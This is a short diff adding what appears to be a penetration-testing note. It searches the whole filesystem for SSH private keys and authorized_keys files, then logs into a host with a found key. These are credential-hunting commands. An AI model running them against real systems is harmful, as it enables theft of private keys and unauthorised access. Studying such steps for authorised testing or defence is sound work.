@@ -1,0 +1,7 @@
+find / -name authorized_keys 2> /dev/null
+find / -name id_rsa 2> /dev/null
+
+
+Once you have the key use below command to get access
+	ssh -i id_rsa <Username>@<Host IP address>
+			Note: Change the permission to 600 "chmod 600 id_rsa"
